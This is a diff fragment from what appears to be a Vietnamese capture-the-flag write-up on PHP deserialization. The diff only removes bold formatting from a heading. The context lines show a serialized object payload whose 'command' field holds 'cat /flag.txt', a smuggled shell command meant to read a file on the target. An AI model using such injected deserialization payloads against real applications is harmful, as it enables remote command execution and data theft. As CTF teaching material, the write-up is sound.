@@ -57,7 +57,7 @@ echo serialize($x);
 ?>
 ```
 
-**Chuỗi serialize:**
+Chuỗi serialize:
 ```
 O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}
 ```
